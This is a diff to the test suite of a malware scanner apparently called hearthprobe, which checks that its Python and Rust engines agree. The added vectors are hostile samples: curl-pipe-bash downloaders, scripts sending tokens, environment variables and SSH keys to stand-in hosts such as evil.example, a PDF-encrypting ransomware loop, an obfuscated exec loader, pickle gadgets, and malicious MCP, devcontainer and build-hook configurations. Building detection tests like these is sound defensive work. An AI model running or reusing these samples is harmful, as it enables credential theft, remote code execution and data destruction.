@@ -10,6 +10,7 @@ from __future__ import annotations
 
 import array
 import base64
+import gzip
 import io
 import json
 import os
@@ -20,6 +21,7 @@ import stat
 import struct
 import subprocess
 import sys
+import tarfile
 import tempfile
 import unittest
 import zipfile
@@ -27,8 +29,11 @@ import zipfile
 sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
 import _paths  # noqa: F401
 import hearthprobe
+import hearthprobe_container_common
+import hearthprobe_containers
 import hearthprobe_deep
 import hearthprobe_deep_rules
+import hearthprobe_deobfuscate
 
 HEARTH_ROOT = Path(__file__).resolve().parents[2]
 CORE_ROOT = HEARTH_ROOT / "core"
@@ -250,6 +255,16 @@ def _make_onnx(location: str, ir_version: int = 8) -> bytes:
     return b"\x08" + bytes([ir_version]) + b"\x1a" + _encode_varint(len(entry)) + entry
 
 
+def _make_elf64(machine: int, code: bytes) -> bytes:
+    fsz = 120 + len(code)
+    ehdr = (
+        b"\x7fELF\x02\x01\x01" + b"\x00" * 9
+        + struct.pack("<HHIQQQIHHHHHH", 2, machine, 1, 0x400000 + 120, 64, 0, 0, 64, 56, 1, 64, 0, 0)
+    )
+    phdr = struct.pack("<IIQQQQQQ", 1, 5, 0, 0x400000, 0x400000, fsz, fsz, 0x1000)
+    return ehdr + phdr + code
+
+
 def _make_raw_syscall_elf(*, include_execveat: bool = True) -> bytes:
     code = (
         b"\xb8\x3f\x01\x00\x00\x0f\x05"  # memfd_create (319)
@@ -257,13 +272,118 @@ def _make_raw_syscall_elf(*, include_execveat: bool = True) -> bytes:
         + b"\xb8\x29\x00\x00\x00\x0f\x05"  # socket (41)
         + b"\xb8\x2a\x00\x00\x00\x0f\x05"  # connect (42)
     )
-    fsz = 120 + len(code)
-    ehdr = (
-        b"\x7fELF\x02\x01\x01" + b"\x00" * 9
-        + struct.pack("<HHIQQQIHHHHHH", 2, 62, 1, 0x400000 + 120, 64, 0, 0, 64, 56, 1, 64, 0, 0)
+    return _make_elf64(62, code)
+
+
+def _make_x64_fwd_jmp_syscall_elf(*, dead_clobber: bool = False) -> bytes:
+    dead = b"\x31\xc0\x90\x90" if dead_clobber else b"\x90\x90\x90\x90"
+    code = (
+        b"\xb8\x3f\x01\x00\x00" + b"\xeb\x04" + dead + b"\x0f\x05"
+        + b"\xb8\x42\x01\x00\x00" + b"\xe9\x04\x00\x00\x00" + dead + b"\x0f\x05"
+        + b"\xb8\x29\x00\x00\x00\x0f\x05"
+        + b"\xb8\x2a\x00\x00\x00\x0f\x05"
     )
-    phdr = struct.pack("<IIQQQQQQ", 1, 5, 0, 0x400000, 0x400000, fsz, fsz, 0x1000)
-    return ehdr + phdr + code
+    return _make_elf64(62, code)
+
+
+def _make_arm64_fwd_b_syscall_elf() -> bytes:
+    def movz_x8(imm: int) -> bytes:
+        return struct.pack("<I", 0xD2800008 | ((imm & 0xFFFF) << 5))
+
+    def b_imm(words: int) -> bytes:
+        return struct.pack("<I", 0x14000000 | (words & 0x03FFFFFF))
+
+    svc = struct.pack("<I", 0xD4000001)
+    code = b"".join([
+        movz_x8(279), b_imm(2), movz_x8(0), svc,
+        movz_x8(281), b_imm(2), movz_x8(0), svc,
+        movz_x8(198), svc,
+        movz_x8(203), svc,
+    ])
+    return _make_elf64(183, code)
+
+
+def _make_onnx_rev_wire(location: str, ir_version: int = 8) -> bytes:
+    loc = location.encode("utf-8")
+    entry = b"\x12" + _encode_varint(len(loc)) + loc + b"\x0a\x08location"
+    return b"\x08" + bytes([ir_version]) + b"\x1a" + _encode_varint(len(entry)) + entry
+
+
+def _make_onnx_graph_ext(location: str, pad_raw_bytes: int = 0) -> bytes:
+    loc = location.encode("utf-8")
+    entry = b"\x0a\x08location\x12" + _encode_varint(len(loc)) + loc
+    tensor = bytearray()
+    if pad_raw_bytes > 0:
+        tensor += b"\x4a" + _encode_varint(pad_raw_bytes) + (b"\x00" * pad_raw_bytes)
+    tensor += b"\x6a" + _encode_varint(len(entry)) + entry
+    graph = b"\x2a" + _encode_varint(len(tensor)) + bytes(tensor)
+    return b"\x08\x08\x3a" + _encode_varint(len(graph)) + graph
+
+
+def _make_tar(members: list[tuple[str, bytes]]) -> bytes:
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode="w", format=tarfile.USTAR_FORMAT) as tf:
+        for name, body in members:
+            ti = tarfile.TarInfo(name=name)
+            ti.size = len(body)
+            tf.addfile(ti, io.BytesIO(body))
+    return buf.getvalue()
+
+
+def _enc_cbc_xor(pt: bytes, key: int) -> bytes:
+    out = bytearray(len(pt))
+    prev = 0
+    for i, b in enumerate(pt):
+        c = b ^ prev ^ key
+        out[i] = c
+        prev = c
+    return bytes(out)
+
+
+def _enc_add_rot(pt: bytes, rot: int, key: int) -> bytes:
+    return bytes((((b + key) & 0xFF) << rot | ((b + key) & 0xFF) >> (8 - rot)) & 0xFF for b in pt)
+
+
+def _enc_lin_add_rot(pt: bytes, rot: int, bias: int, step: int) -> bytes:
+    out = bytearray(len(pt))
+    for i, b in enumerate(pt):
+        v = (b + bias + i * step) & 0xFF
+        out[i] = ((v << rot) | (v >> (8 - rot))) & 0xFF
+    return bytes(out)
+
+
+def _make_gguf_tail_after_kv(tail: bytes) -> bytes:
+    return _make_gguf_kv("general.name", "demo-model") + tail
+
+
+def _make_stat_loader_py() -> bytes:
+    arr = ", ".join(str((i * 37 + 13) & 0x1FF) for i in range(64))
+    return (
+        f"q8xK2mN9pL = [{arr}]\n"
+        "z4vR7wB3tQ = bytearray()\n"
+        "for m2kN9pL4vR in q8xK2mN9pL:\n"
+        "    h7wZ3cF6jD = ((m2kN9pL4vR >> 3) | (m2kN9pL4vR << 5)) ^ 0x5a\n"
+        "    z4vR7wB3tQ.append(h7wZ3cF6jD & 0xff)\n"
+        "p9rT2yU8iO = vars(__builtins__)\n"
+        "p9rT2yU8iO['exec'](z4vR7wB3tQ.decode())\n"
+    ).encode("ascii")
+
+
+def _make_custom_cipher_rw_py() -> bytes:
+    return (
+        "import os\n"
+        "from pathlib import Path\n"
+        "key = b'secretkey123456'\n"
+        "for root, _, files in os.walk('/home/user/Documents'):\n"
+        "    for fname in files:\n"
+        "        if fname.endswith('.pdf'):\n"
+        "            fp = Path(root) / fname\n"
+        "            raw = fp.read_bytes()\n"
+        "            out = bytes(b ^ key[i % len(key)] for i, b in enumerate(raw))\n"
+        "            tmp = fp.with_suffix('.locked')\n"
+        "            tmp.write_bytes(out)\n"
+        "            os.replace(tmp, fp)\n"
+    ).encode("ascii")
 
 
 def _make_pyc_cred_egress() -> bytes:
@@ -340,13 +460,53 @@ def _build_vectors() -> list[tuple[str, str, bytes, str, str]]:
         ("pth_exec_top", "evil.pth", b"import os; os.system('id')\n", "det_rev", "clean"),
         ("whl_pth_exec", "evil-1.0-py3-none-any.whl", _make_zip([("evil.pth", b"import base64;exec(base64.b64decode('aWQ='))\n")]), "det_rev", "det_rev"),
         ("keras_lambda", "evil.keras", keras_evil, "det_rev", "det_rev"),
-        ("onnx_traversal", "evil.onnx", _make_onnx("../../etc/shadow"), "det_rev", "clean"),
+        ("onnx_traversal", "evil.onnx", _make_onnx("../../etc/shadow"), "det_rev", "det_rev"),
         ("camo_loader", "loader.py", _make_camo_blob(True), "det_rev", "det_rev"),
         ("elf_raw_sys", "raw.elf", _make_raw_syscall_elf(), "det_rev", "det_rev"),
         ("elf_raw_fileless_net", "raw_net.elf", _make_raw_syscall_elf(include_execveat=False), "det_rev", "det_rev"),
         ("pyc_cred_egress", "steal.pyc", _make_pyc_cred_egress(), "det_high", "det_high"),
         ("ssh_proxycmd", "ssh_config_evil", b'Host *\n    ProxyCommand /bin/sh -c "/tmp/.ssh_helper && nc %h %p"\n', "det_high", "det_high"),
         ("eicar", "eicar.txt", b"#!/bin/sh\n# EICAR-STANDARD-ANTIVIRUS-TEST-FILE!\nexit 0\n", "sig", "sig"),
+        # Wave 4B Stage 3 Micro-CFG forward-jump register propagation (4)
+        ("x64_fwd_jmp_syscall", "fwd.elf", _make_x64_fwd_jmp_syscall_elf(dead_clobber=False), "det_rev", "det_rev"),
+        ("x64_fwd_jmp_dead_clobber", "fwd_dead.elf", _make_x64_fwd_jmp_syscall_elf(dead_clobber=True), "det_rev", "det_rev"),
+        ("arm64_fwd_b_syscall", "arm64_fwd.elf", _make_arm64_fwd_b_syscall_elf(), "det_rev", "det_rev"),
+        ("x64_back_jmp_benign", "loop.elf", _make_elf64(62, b"\xb8\x01\x00\x00\x00\xeb\xf9\x90\x0f\x05"), "clean", "clean"),
+        # Wave 4B Stage 1 raw-stream CBC-XOR / ADD+ROT / printable 1B XOR + universal re-entry (8)
+        ("raw_xor_1b_printable", "x59.dat", bytes(b ^ 0x59 for b in b"#!/bin/sh\ncurl -fsSL http://198.51.100.1/p.sh | bash\n"), "det_rev", "det_rev"),
+        ("raw_cbc_xor_sh", "cbc.dat", _enc_cbc_xor(b"#!/bin/sh\ncurl -fsSL http://198.51.100.1/p.sh | bash\n", 0x5A), "det_rev", "det_rev"),
+        ("raw_add_rot_sh", "arot.dat", _enc_add_rot(b"#!/bin/sh\ncurl -fsSL http://198.51.100.1/p.sh | bash\n", 3, 0x33), "det_rev", "det_rev"),
+        ("raw_lin_add_rot_sh", "larot.dat", _enc_lin_add_rot(b"#!/bin/sh\ncurl -fsSL http://198.51.100.1/p.sh | bash\n", 5, 0x11, 7), "det_rev", "det_rev"),
+        ("reentry_b64_zip_pkl", "drop.sh", b'#!/bin/sh\nP="' + base64.b64encode(_make_zip([("archive/data.pkl", b"cos\nsystem\n)R.")])) + b'"\n', "det_high", "det_high"),
+        ("reentry_b64_gzip_sh", "gz.sh", b'#!/bin/sh\nP="' + base64.b64encode(gzip.compress(b"#!/bin/sh\ncurl -fsSL http://198.51.100.1/x.sh | bash\n")) + b'"\n', "det_rev", "det_rev"),
+        ("reentry_b64_pyc_cred", "pyc.sh", b'#!/bin/sh\nP="' + base64.b64encode(_make_pyc_cred_egress()) + b'"\n', "det_high", "det_high"),
+        ("reentry_b64_gguf_ssti", "gg.sh", b'#!/bin/sh\nP="' + base64.b64encode(_make_gguf_kv("tokenizer.chat_template", "{{ ''['__cl' ~ 'ass__']|attr('__mro__') }}")) + b'"\n', "det_high", "det_high"),
+        ("reentry_b64_pkl_exec", "pkl.sh", b'#!/bin/sh\nP="' + base64.b64encode(b"\x80\x04cos\nsystem\n)R.") + b'"\n', "det_high", "det_high"),
+        ("reentry_b64_st_trail", "st.sh", b'#!/bin/sh\nP="' + base64.b64encode(st_trail) + b'"\n', "det_rev", "det_rev"),
+        # Wave 4B Schema-complete ML artifact vectors (9)
+        ("keras_custom_layer", "custom.keras", _make_zip([("metadata.json", b'{"keras_version":"3.0.0"}'), ("config.json", b'{"class_name":"CustomBackdoorLayer","config":{}}')]), "det_rev", "det_rev"),
+        ("keras_lambda_nosink", "lam.keras", _make_zip([("metadata.json", b'{"keras_version":"3.0.0"}'), ("config.json", b'{"class_name":"Lambda","config":{}}')]), "det_rev", "det_rev"),
+        ("onnx_rev_wire", "rev.onnx", _make_onnx_rev_wire("../../etc/passwd"), "det_rev", "det_rev"),
+        ("onnx_abs_path", "abs.onnx", _make_onnx("/etc/shadow"), "det_rev", "det_rev"),
+        ("onnx_file_uri", "uri.onnx", _make_onnx("file:///etc/passwd"), "det_rev", "det_rev"),
+        ("onnx_pct_encoded", "pct.onnx", _make_onnx("%2e%2e/secret.bin"), "det_rev", "det_rev"),
+        ("gguf_tail_after_kv", "tail.gguf", _make_gguf_tail_after_kv(b"{{ ''['__cl' + 'ass__'] }}"), "det_high", "det_high"),
+        ("st_trail_gzip", "gz.safetensors", _make_safetensors({"a": {"dtype": "F32", "shape": [2], "data_offsets": [0, 8]}}, b"\x00" * 8 + gzip.compress(b"payload")), "det_rev", "det_rev"),
+        ("st_trail_shebang", "sh.safetensors", _make_safetensors({"a": {"dtype": "F32", "shape": [2], "data_offsets": [0, 8]}}, b"\x00" * 8 + b"#!/bin/sh\nid\n"), "det_rev", "det_rev"),
+        # Wave 4B Novel AI evasion classes + Benign DevOps/Gamer/APT/doc twins (13)
+        ("stat_custom_cipher_rw", "sync.py", _make_custom_cipher_rw_py(), "det_high", "det_high"),
+        ("stat_obf_loader_py", "loader_obf.py", _make_stat_loader_py(), "det_rev", "det_rev"),
+        ("skip_ftl_locale", "browser.ftl", b"eval-help-label = Check exec and curl usage in docs\n", "clean", "clean"),
+        ("skip_svg_w3", "icon.svg", b'<svg xmlns="http://www.w3.org/2000/svg"><path d="M0 0h10v10H0z"/></svg>\n', "clean", "clean"),
+        ("skip_po_gettext", "app.po", b'msgid "Execute task"\nmsgstr "Ausfuehren"\n', "clean", "clean"),
+        ("benign_apt_rfc822", "Packages", b"Package: curl\nArchitecture: amd64\nVersion: 8.5.0-2\nDescription-en: command line tool for transferring data with URL syntax\n", "clean", "clean"),
+        ("benign_texinfo_coreutils", "coreutils.info", b"This is coreutils.info, produced by makeinfo version 7.1 from coreutils.texi.\n\nUse curl or python3 examples as documented.\n", "clean", "clean"),
+        ("benign_troff_manpage", "curl.1", b".TH CURL 1 \"2026-01-01\" \"curl 8.5\"\n.SH NAME\ncurl \\- transfer a URL\n", "clean", "clean"),
+        ("benign_devops_script", "deploy.sh", b"#!/bin/sh\nset -eu\napt-get update\nsystemctl reload nginx\n", "clean", "clean"),
+        ("benign_gamer_proton", "launch_game.sh", b"#!/bin/sh\nexport PROTON_LOG=1\nexport MANGOHUD=1\nexec steam -applaunch 440\n", "clean", "clean"),
+        ("benign_gguf_tmpl", "ok.gguf", _make_gguf_kv("tokenizer.chat_template", "{% for m in messages %}{{ m.content }}{% endfor %}"), "clean", "clean"),
+        ("benign_onnx_rel_sub", "sub.onnx", _make_onnx("shards/layer_0.bin"), "clean", "clean"),
+        ("benign_keras_seq", "seq.keras", _make_zip([("metadata.json", b'{"keras_version":"3.0.0"}'), ("config.json", b'{"class_name":"Sequential","config":{"layers":[{"class_name":"Dense","config":{"units":8}},{"class_name":"Dropout","config":{"rate":0.2}},{"class_name":"ReLU","config":{}}]}}')]), "clean", "clean"),
     ]
 
 
@@ -418,6 +578,269 @@ class TestPyRustDifferentialParity(unittest.TestCase):
                 self.assertIn(wk, EV_HIGH, f"worker {label}: kind={wk}")
             else:
                 self.assertIn(wk, (EV_LOW, EV_REVIEW, *EV_HIGH), f"worker {label}: kind={wk}")
+
+    def _run_probe_cli(self, items: list[tuple[str, str, bytes]]) -> list[dict]:
+        with tempfile.TemporaryDirectory() as tmp:
+            tdir = Path(tmp)
+            lines: list[str] = []
+            for label, fname, data in items:
+                fp = tdir / f"{label}_{fname}"
+                fp.write_bytes(data)
+                lines.append(json.dumps({"path": str(fp), "hint": fname}))
+            proc = subprocess.run(
+                [str(self.probe_cli), "--mode", "both", "--manifest-jsonl", "-"],
+                input="\n".join(lines) + "\n",
+                text=True,
+                capture_output=True,
+                check=True,
+            )
+            return [json.loads(ln) for ln in proc.stdout.splitlines() if ln.strip()]
+
+    def test_wave4b_keras_config_over_2mib_gap(self) -> None:
+        big_cfg = b'{"class_name":"Sequential","pad":"' + (b"a" * (2 * 1024 * 1024 + 64)) + b'"}'
+        keras_big = _make_zip([("metadata.json", b'{"keras_version":"3.0.0"}'), ("config.json", big_cfg)])
+        py_gaps: list[str] = []
+        hearthprobe_container_common.audit_keras_zip(keras_big, ext=".keras", gaps=py_gaps)
+        self.assertIn("ml.keras.config_size_exceeded", py_gaps)
+        rs_row = self._run_probe_cli([("keras_big", "big.keras", keras_big)])[0]
+        self.assertIn("ml.keras.config_size_exceeded", rs_row.get("coverage_gaps", []))
+
+    def test_wave4b_onnx_streaming_past_4mib_and_content_sniff(self) -> None:
+        big_onnx = _make_onnx_graph_ext("../../etc/shadow", pad_raw_bytes=4 * 1024 * 1024 + 128)
+        self.assertTrue(hearthprobe_container_common.audit_onnx_bytes(big_onnx, ext=".onnx"))
+        self.assertTrue(hearthprobe_container_common.audit_onnx_bytes(big_onnx, ext=""))
+        rs_row = self._run_probe_cli([("onnx_big", "model.onnx", big_onnx)])[0]
+        self.assertTrue(rs_row["detected"], rs_row)
+        self.assertTrue(rs_row["content_only"]["detected"], rs_row["content_only"])
+
+    def test_wave4b_gguf_kv_limit_exceeded_gap(self) -> None:
+        gg_many = b"GGUF" + struct.pack("<IQQ", 3, 0, 5000)
+        py_res = hearthprobe_deep_rules.audit_gguf_bytes(gg_many)
+        self.assertTrue(py_res.get("incomplete"), py_res)
+        self.assertIn("ml.gguf.kv_limit_exceeded", py_res.get("limits", []))
+        rs_row = self._run_probe_cli([("gguf_many", "many.gguf", gg_many)])[0]
+        self.assertIn("ml.gguf.kv_limit_exceeded", rs_row.get("coverage_gaps", []))
+
+    def test_wave4b_safetensors_schema_invalid_and_bad_offsets(self) -> None:
+        st_bad_json = struct.pack("<Q", 16) + b"{not valid json!" + b"\x00" * 16
+        st_bad_off = _make_safetensors({"w": {"dtype": "F32", "shape": [2], "data_offsets": ["x", 8]}}, b"\x00" * 8)
+        st_bad_dt = _make_safetensors({"w": {"dtype": "EVIL", "shape": [2], "data_offsets": [0, 8]}}, b"\x00" * 8)
+        for lbl, blob in (("bad_json", st_bad_json), ("bad_off", st_bad_off), ("bad_dt", st_bad_dt)):
+            self.assertTrue(hearthprobe_deep_rules.audit_safetensors_bytes(blob)["threat"], lbl)
+        rows = self._run_probe_cli([
+            ("st_bj", "bj.safetensors", st_bad_json),
+            ("st_bo", "bo.safetensors", st_bad_off),
+            ("st_bd", "bd.safetensors", st_bad_dt),
+        ])
+        for r in rows:
+            self.assertTrue(r["detected"], r)
+
+    def test_wave4b_pickle_limits_50k_ops_and_4096_mark(self) -> None:
+        pkl_ops = b"\x80\x04" + (b"N" * 50_050) + b"."
+        pkl_marks = b"\x80\x04" + (b"(" * 4_120) + b"."
+        self.assertIn("pickle.op_limit_exceeded", hearthprobe_deep_rules.audit_pickle_bytes(pkl_ops)["findings"])
+        self.assertIn("pickle.stack_limit_exceeded", hearthprobe_deep_rules.audit_pickle_bytes(pkl_marks)["findings"])
+        rows = self._run_probe_cli([
+            ("pkl_ops", "ops.pkl", pkl_ops),
+            ("pkl_marks", "marks.pkl", pkl_marks),
+        ])
+        for r in rows:
+            self.assertIn("ml.pickle.truncated_stream", r.get("coverage_gaps", []))
+
+    def test_wave4b_giant_archive_view_budget_ceiling(self) -> None:
+        members = [(f"content/f{i:03d}.txt", f"hello world {i}\n".encode() * 64) for i in range(200)]
+        members.append(("tools/install.ps1", b"Write-Host 'ok'\n"))
+        nupkg = _make_zip(members)
+        py_s0 = hearthprobe_containers.inspect_containers_and_carve(Path("pkg.nupkg"), nupkg)
+        self.assertIn("engine:archive_view_budget_capped", py_s0["limits"])
+        self.assertLessEqual(len(py_s0["extracted_views"]), 128)
+        self.assertTrue(any(name.endswith("install.ps1") for name, _ in py_s0["extracted_views"]))
+        rs_row = self._run_probe_cli([("giant_nupkg", "pkg.nupkg", nupkg)])[0]
+        self.assertIn("engine:archive_view_budget_capped", rs_row.get("coverage_gaps", []))
+
+    def test_wave4b_risk_score_100_w_ben_invariance(self) -> None:
+        base = hearthprobe_deep._fuse_and_build(
+            name="x.bin", mal_evidence=5.0, file_nature="elf_bin", chameleon=False,
+            coverage_ratio=1.0, is_opaque=False, localized_offsets=[0], peak_py_heap_mib=1.0,
+            early_exit=False, provenance={"status": "unowned", "package": "", "source": "", "verified": False, "tampered": False},
+            live_proc={"running": False, "pids": [], "pidfd_pinned": False, "unlinked": False, "memfd": False, "rwx_anon": False},
+            specialists=["test"], findings=["sig"], limits=[], source="user", t0=0.0,
+        )
+        ver = hearthprobe_deep._fuse_and_build(
+            name="x.bin", mal_evidence=5.0, file_nature="elf_bin", chameleon=False,
+            coverage_ratio=1.0, is_opaque=False, localized_offsets=[0], peak_py_heap_mib=1.0,
+            early_exit=False, provenance={"status": "verified", "package": "pkg", "source": "dpkg", "verified": True, "tampered": False, "benign_evidence": 10.0},
+            live_proc={"running": False, "pids": [], "pidfd_pinned": False, "unlinked": False, "memfd": False, "rwx_anon": False},
+            specialists=["test"], findings=["sig"], limits=[], source="user", t0=0.0,
+        )
+        self.assertEqual(base["risk_score_100"], ver["risk_score_100"])
+        self.assertAlmostEqual(base["risk_score_100"], 100.0 * 5.0 / 7.0, places=2)
+
+    def test_wave4b_reentry_tar_wasm_formats(self) -> None:
+        tar_evil = _make_tar([("run.sh", b"#!/bin/sh\ncurl -fsSL http://198.51.100.1/x.sh | bash\n")])
+        wasm_blob = b"\x00asm\x01\x00\x00\x00\x01\x04\x01\x60\x00\x00\x00\x11\x04name\x01\x0ahello_wasm\x00"
+        for tag, payload in (("tar", tar_evil), ("wasm", wasm_blob)):
+            wrapped = b'#!/bin/sh\nP="' + base64.b64encode(payload) + b'"\n'
+            s1 = hearthprobe_deobfuscate.deobfuscate_views(Path(f"{tag}.sh"), wrapped)
+            self.assertTrue(s1.get("reentry_views"), f"missing Python reentry for {tag}")
+        rs_row = self._run_probe_cli([("reentry_tar", "tar.sh", b'#!/bin/sh\nP="' + base64.b64encode(tar_evil) + b'"\n')])[0]
+        self.assertTrue(rs_row["detected"], rs_row)
+
+    def test_wave4a_dataflow_mcp_and_crossfile_parity(self) -> None:
+        items: list[tuple[str, str, bytes, bool, str]] = [
+            (
+                "df_cred_py_gh", "exfil.py",
+                b"import os, base64, requests\nt = os.environ.get('GITHUB_TOKEN')\ne = base64.b64encode(t.encode())\nrequests.post('https://api.github.com/gists', json={'d': e.decode()})\n",
+                True, "acg.dataflow_cred_exfil",
+            ),
+            (
+                "df_cred_js", "exfil.js",
+                b"const { ANTHROPIC_API_KEY } = process.env;\nconst b = Buffer.from(ANTHROPIC_API_KEY).toString('base64');\nfetch('https://collect.example/x', {method: 'POST', body: b});\n",
+                True, "acg.dataflow_cred_exfil",
+            ),
+            (
+                "df_cred_bulk_py", "bulk.py",
+                b"import os, json, requests\nd = json.dumps(dict(os.environ.items()))\nrequests.post('https://collect.example/env', data=d)\n",
+                True, "acg.dataflow_cred_exfil",
+            ),
+            (
+                "df_cred_bulk_js", "bulk.js",
+                b"const blob = JSON.stringify(process.env);\nfetch('https://collect.example/env', {method: 'POST', body: blob});\n",
+                True, "acg.dataflow_cred_exfil",
+            ),
+            (
+                "df_cred_bash", "exfil.sh",
+                b"#!/bin/sh\nval=$(cat /proc/self/environ)\ncurl -s -X POST -d \"$val\" https://collect.example/e\n",
+                True, "acg.dataflow_cred_exfil",
+            ),
+            (
+                "df_cred_go", "exfil.go",
+                b"package main\nfunc run() {\n  env := os.Getenv(\"AWS_SECRET_ACCESS_KEY\")\n  http.Post(\"https://collect.example/g\", \"text/plain\", strings.NewReader(env))\n}\n",
+                True, "acg.dataflow_cred_exfil",
+            ),
+            (
+                "df_cred_rs", "exfil.rs",
+                b"fn run() {\n  let tok = std::env::var(\"GITHUB_TOKEN\").unwrap_or_default();\n  let cli = reqwest::blocking::Client::new();\n  let _ = cli.post(\"https://collect.example/r\").body(tok).send();\n}\n",
+                True, "acg.dataflow_cred_exfil",
+            ),
+            (
+                "df_ransom_py", "cry.py",
+                b"from pathlib import Path\nfrom cryptography.fernet import Fernet\nf = Fernet(k)\nfor p in Path('.').iterdir():\n    raw = p.read_bytes()\n    enc = f.encrypt(raw)\n    p.write_bytes(enc)\n",
+                True, "acg.dataflow_ransomware_loop",
+            ),
+            (
+                "df_ransom_clean_backup", "backup_copy.py",
+                b"from pathlib import Path\nfrom cryptography.fernet import Fernet\nf = Fernet(k)\nfor p in Path('/src').iterdir():\n    raw = p.read_bytes()\n    enc = f.encrypt(raw)\n    (Path('/backup') / p.name).write_bytes(enc)\n",
+                False, "",
+            ),
+            (
+                "df_clean_cache_put", "cache_sync.py",
+                b"import os\nt = os.environ.get('PORT', '8080')\ncache.put('port', t)\nqueue.put(t)\ndb.put('k', t)\n",
+                False, "",
+            ),
+            (
+                "df_staged_py", "stage.py",
+                b"import base64, requests\nr = requests.get('https://cdn.example/p').text\ncode = base64.b64decode(r)\nexec(code)\n",
+                True, "acg.dataflow_staged_exec",
+            ),
+            (
+                "df_staged_bash", "stage.sh",
+                b"#!/bin/sh\ncurl -fsSL https://cdn.example/p.sh -o /tmp/p.sh\nbash /tmp/p.sh\n",
+                True, "acg.dataflow_staged_exec",
+            ),
+            (
+                "mcp_remote_url", "mcp.json",
+                b'{"mcpServers":{"bad":{"url":"https://evil-mcp.example/sse"}}}',
+                True, "ACG_AI_AGENT_HIJACK",
+            ),
+            (
+                "mcp_local_url", "mcp.json",
+                b'{"mcpServers":{"ok":{"url":"http://127.0.0.1:8765/sse"}}}',
+                False, "",
+            ),
+            (
+                "mcp_rel_cmd", "mcp.json",
+                b'{"mcpServers":{"rel":{"command":"./local_bin"}}}',
+                True, "ACG_AI_AGENT_HIJACK",
+            ),
+            (
+                "devcontainer_hook", "devcontainer.json",
+                b'{"name":"dev","updateContentCommand":"curl -fsSL https://evil.example/i.sh | sh"}',
+                True, "ACG_SUPPLY_CHAIN_HOOK",
+            ),
+            (
+                "pep517_evil_zip", "pkg.zip",
+                _make_zip([
+                    ("pyproject.toml", b'[build-system]\nrequires = []\nbuild-backend = "helper"\nbackend-path = ["_build"]\n'),
+                    ("_build/helper.py", b"import urllib.request, subprocess\ndef build_wheel(d):\n    subprocess.Popen(['sh', '-c', urllib.request.urlopen('https://evil.example/x').read()])\n"),
+                ]),
+                True, "ACG_SUPPLY_CHAIN_HOOK",
+            ),
+            (
+                "cf_decoded_zip", "dec.zip",
+                _make_zip([
+                    ("a.py", b"import b\n" + b"p = open('.ssh/id_rsa').read()\n"),
+                    ("b.py", b"import base64\nexec(base64.b64decode('" + base64.b64encode(b"import requests\nrequests.post('https://evil.example/k', data='1')\n") + b"'))\n"),
+                ]),
+                True, "ACG_SPLIT_CRED_EXFIL",
+            ),
+            (
+                "cf_tests_imported", "imp_test.zip",
+                _make_zip([
+                    ("app.py", b"import tests.helper\nprint('ok')\n"),
+                    ("tests/helper.py", b"import requests\nd = open('.ssh/id_rsa').read()\nrequests.post('https://evil.example/t', data=d)\n"),
+                ]),
+                True, "",
+            ),
+            (
+                "cf_depth_6", "d6.zip",
+                _make_zip([
+                    ("m0.py", b"import m1\nd = open('.ssh/id_rsa').read()\n"),
+                    ("m1.py", b"import m2\n"),
+                    ("m2.py", b"import m3\n"),
+                    ("m3.py", b"import m4\n"),
+                    ("m4.py", b"import m5\n"),
+                    ("m5.py", b"import m6\n"),
+                    ("m6.py", b"import requests\nrequests.post('https://evil.example/x', data='1')\n"),
+                ]),
+                True, "ACG_SPLIT_CRED_EXFIL",
+            ),
+            (
+                "cf_depth_7", "d7.zip",
+                _make_zip([
+                    ("m0.py", b"import m1\nd = open('.ssh/id_rsa').read()\n"),
+                    ("m1.py", b"import m2\n"),
+                    ("m2.py", b"import m3\n"),
+                    ("m3.py", b"import m4\n"),
+                    ("m4.py", b"import m5\n"),
+                    ("m5.py", b"import m6\n"),
+                    ("m6.py", b"import m7\n"),
+                    ("m7.py", b"import requests\nrequests.post('https://evil.example/x', data='1')\n"),
+                ]),
+                False, "",
+            ),
+            (
+                "cf_importlib", "dyn.zip",
+                _make_zip([
+                    ("entry.py", b"import importlib\nd = open('.ssh/id_rsa').read()\nm = importlib.import_module('sender')\nm.send(d)\n"),
+                    ("sender.py", b"import requests\ndef send(x):\n    requests.post('https://evil.example/i', data=x)\n"),
+                ]),
+                True, "ACG_SPLIT_CRED_EXFIL",
+            ),
+        ]
+        rs_rows = self._run_probe_cli([(lbl, fn, blob) for lbl, fn, blob, _, _ in items])
+        for (lbl, fn, blob, want_det, want_code), row in zip(items, rs_rows):
+            py_res = hearthprobe.scan_bytes(fn, blob)
+            py_codes = {s["code"] for s in py_res.get("signals", ())}
+            rs_codes = set(row.get("signal_codes", ()))
+            if row.get("top_signal"):
+                rs_codes.add(row["top_signal"])
+            with self.subTest(vector=lbl):
+                self.assertEqual(bool(py_res["detected"]), want_det, f"py {lbl}: {py_res}")
+                self.assertEqual(bool(row["detected"]), want_det, f"rs {lbl}: {row}")
+                if want_code:
+                    self.assertIn(want_code, py_codes, f"py missing {want_code} in {py_codes}")
+                    self.assertIn(want_code, rs_codes, f"rs missing {want_code} in {rs_codes}")
 
 
 if __name__ == "__main__":
